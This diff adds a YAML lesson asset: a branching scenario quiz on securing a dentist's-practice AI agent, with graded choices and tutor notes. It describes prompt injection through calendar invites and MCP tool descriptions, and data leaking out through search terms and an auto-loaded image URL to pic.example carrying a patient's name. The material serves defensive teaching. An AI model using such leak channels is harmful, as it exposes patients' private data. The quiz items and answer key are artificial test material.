@@ -1,0 +1,136 @@
+asset_id: ccdvp_attack_ways_in_and_out
+lesson_id: ccdvp-attack-your-own-agent
+widget_kind: scenario_walkthrough
+title: "The agent of a dentist's practice"
+subtitle: "It books appointments, looks up patients and sends reminders."
+task_statement_ids:
+  - ccdvp-threat-defense-and-adversarial-testing-for-agentic-systems
+source_refs:
+  - ref_type: doc_slug
+    ref_value: "platform/managed-agents-secure-deployment"
+    scope_constraint: standard
+  - ref_type: doc_slug
+    ref_value: "mcp/local-server-security"
+    scope_constraint: standard
+  - ref_type: doc_slug
+    ref_value: "anthropic-research/how-we-contain-claude"
+    scope_constraint: standard
+  - ref_type: doc_slug
+    ref_value: "owasp/llm-top-10"
+    scope_constraint: standard
+tutor_notes: >-
+  Decision 1 asks who can write a text, not who can read it and not how private it is. Decision 2
+  shows two quiet ways out: search words reach the search provider even when the results are limited
+  to some sites, and a browser loads a picture's address by itself. A list of sites does close the
+  way out through pages that the agent opens. The lasting answer is to keep
+  private data away from the agent that reads strangers' text. Decision 3 has no attacker: the cause
+  is too many rights, used alone, which is Excessive Agency (LLM06:2025). Two options name it, and
+  only one of them acts on the result. The owner belongs to
+  Govern, the list of risks to Map, the test to Measure and the fix to Manage. Before a decision is
+  made, don't name the option. A good hint for each: who can write this, where does this go, what
+  does the job need? "A person approves" is an approval gate: one call of this agent waits for a yes. It isn't the approval flow of a team of agents, where a helper's call is held, shown to a person with its values, and then resumed or rejected.
+stages:
+  - stage_id: stage_ways_in
+    beat_id: beat_1_ways_in_and_out
+    title: "Decision 1: The drawing has a gap"
+    prompt_markdown: >-
+      Your drawing shows one way in: the chat with patients. The agent also uses the sources below.
+      Which pair do you add as ways in?
+    context_note: "An outside company runs the reminder server. The agent uses it over MCP."
+    choices:
+      - choice_id: in_private_lists
+        label: "The list of the staff's home addresses, and the practice's bank details"
+        consequence_markdown: >-
+          These are what an attacker wants to take out. Only the office writes them, so no stranger
+          can hide an order there. Draw them as private data.
+        tradeoff_note: "Good to have on the drawing, but the way in is still missing."
+        risk_level: high
+        next_stage_id: stage_ways_out
+      - choice_id: in_invites_and_tools
+        label: "The titles of calendar invites, and the tool descriptions of the reminder server"
+        consequence_markdown: >-
+          A patient can write anything into the title of an invite. And the outside company writes
+          the tool descriptions, which Claude reads before it uses a tool. Both are a stranger's
+          text, although nobody typed them into the chat.
+        tradeoff_note: "The list gets longer: uploads, shared documents and tool results belong on it too."
+        risk_level: low
+        next_stage_id: stage_ways_out
+      - choice_id: in_public_pages
+        label: "The price list on the practice's website, and the page with its opening hours"
+        consequence_markdown: >-
+          The whole world can read these pages, but only the practice writes them. For a way in, it
+          counts who can write a text, not who can read it.
+        tradeoff_note: "If visitors could leave comments on a page, it would belong on the drawing."
+        risk_level: medium
+        next_stage_id: stage_ways_out
+  - stage_id: stage_ways_out
+    beat_id: beat_1_ways_in_and_out
+    title: "Decision 2: Mail is off, and data still leaves"
+    prompt_markdown: >-
+      The agent can't send mail any more. But today's log shows two odd things after a strange
+      invite: a web search for `Anna Berg unpaid bill`, and a chat reply with a picture from
+      `https://pic.example/x.png?n=Anna+Berg`. A browser loads such a picture by itself. What do you
+      change?
+    context_note: "The agent reads invites, sees all patient files, and can search the web."
+    choices:
+      - choice_id: out_prompt_line
+        label: "Write in the system prompt: no patient names in searches or pictures"
+        consequence_markdown: >-
+          This helps on a normal day. But Claude has to follow the line, and the next invite can talk
+          Claude out of it. Both ways out stay open.
+        tradeoff_note: "A cheap extra, but not something to rely on alone."
+        risk_level: high
+        next_stage_id: stage_rights
+      - choice_id: out_search_sites
+        label: "Limit the web search to results from a few sites that you trust"
+        consequence_markdown: >-
+          The limit decides which sites come back as results. The search words go to the search
+          provider all the same, with Anna's name in them. And the picture never was a search.
+        tradeoff_note: "Against a page that the agent opens itself, such a list does help: other sites stay closed."
+        risk_level: medium
+        next_stage_id: stage_rights
+      - choice_id: out_split_agents
+        label: "Give the agent that reads invites no access to the patient files"
+        consequence_markdown: >-
+          An order can still come in, but it finds no private data to take away. A second agent looks
+          up patients. It never sees the invite, only fields that your code has checked, such as a date.
+        tradeoff_note: "Two agents are more work to build. As second guards, your chat page can refuse pictures from other sites, and a tool that opens pages can refuse sites that aren't on your list."
+        risk_level: low
+        next_stage_id: stage_rights
+  - stage_id: stage_rights
+    beat_id: beat_1_ways_in_and_out
+    title: "Decision 3: A whole day is gone"
+    prompt_markdown: >-
+      NIST, a US agency for standards, splits the work on AI risks into four parts: Govern (who
+      decides), Map (what can go wrong), Measure (test it) and Manage (act on the result). Your
+      practice has an owner, a list of risks and a test. In the test, the agent misread an honest
+      message at night. With the rights of the practice's admin, it deleted a whole day of
+      appointments. What do you write under Manage?
+    context_note: "The codes in the answers, such as `LLM01:2025`, come from OWASP, an open security community. It numbers ten risks of apps that use a model."
+    choices:
+      - choice_id: rights_screen
+        label: "`LLM01:2025` Prompt Injection: put a stronger screen before the messages"
+        consequence_markdown: >-
+          Prompt injection is a planted text that steers Claude. Here, the message was honest, so a
+          screen has nothing to catch. At the next misunderstanding, the agent can delete a day
+          again.
+        tradeoff_note: "A good answer to another risk. It costs time on each message."
+        risk_level: high
+        next_stage_id: null
+      - choice_id: rights_list_and_test
+        label: "`LLM06:2025` Excessive Agency: add it to the list of risks, and repeat the test each night"
+        consequence_markdown: >-
+          The name is right: the agent had too many rights. But the list belongs to Map, and the test
+          to Measure. Nobody has acted on the result yet, so the agent can delete the next day too.
+        tradeoff_note: "Worth doing as well. The repeated test shows whether the fix under Manage holds."
+        risk_level: medium
+        next_stage_id: null
+      - choice_id: rights_fewer
+        label: "`LLM06:2025` Excessive Agency: calendar rights only, and a person approves deleting"
+        consequence_markdown: >-
+          Excessive agency means too many tools, too many rights or too much done alone. Now a mistake
+          at night waits for a yes. The owner was Govern, the list was Map, the test was Measure, and
+          this fix is Manage.
+        tradeoff_note: "Deleting waits until somebody is awake. For more actions like this one, see NIST AI 600-1, its profile for generative AI."
+        risk_level: low
+        next_stage_id: null
